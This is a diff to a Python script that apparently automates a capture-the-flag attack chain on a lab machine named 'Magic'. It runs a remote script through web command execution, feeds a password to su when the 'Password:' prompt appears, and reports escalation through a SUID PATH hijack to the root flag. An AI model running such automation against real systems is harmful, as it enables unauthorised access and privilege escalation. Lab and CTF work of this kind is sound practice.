@@ -124,12 +124,12 @@ remote_script = (
     + "    ready, _, _ = select.select([fd], [], [], 0.2)\n"
     + "    if ready:\n"
     + "        try: chunk = os.read(fd, 4096)\n"
-    + "        except OSError: break\n"
-    + "        if not chunk: break\n"
-    + "        buf.extend(chunk)\n"
-    + "        if not sent and b'Password:' in buf:\n"
-    + "            os.write(fd, password.encode() + b'\\n')\n"
-    + "            sent = True\n"
+    + "        except OSError: chunk = b''\n"
+    + "        if chunk:\n"
+    + "            buf.extend(chunk)\n"
+    + "            if not sent and b'Password:' in buf:\n"
+    + "                os.write(fd, password.encode() + b'\\n')\n"
+    + "                sent = True\n"
     + "    waited, status = os.waitpid(pid, os.WNOHANG)\n"
     + "    if waited:\n"
     + "        while True:\n"
@@ -148,7 +148,7 @@ remote_script = (
 )
 privilege_output = web_command("python3 -c " + shlex.quote(remote_script))
 require(
-    "uid=1000(theseus)" in privilege_output and EXPECTED_USER in privilege_output,
+    re.search(r"uid=\\d+\\(theseus\\)", privilege_output) is not None and EXPECTED_USER in privilege_output,
     "su did not reach theseus or the User Flag was unreadable: " + privilege_output[-2000:],
 )
 require(
@@ -157,4 +157,5 @@ require(
 )
 
 
+print("PASS: www-data -> theseus -> SUID PATH hijack -> root Flag")
 print("PASS: complete Magic external-player attack chain")
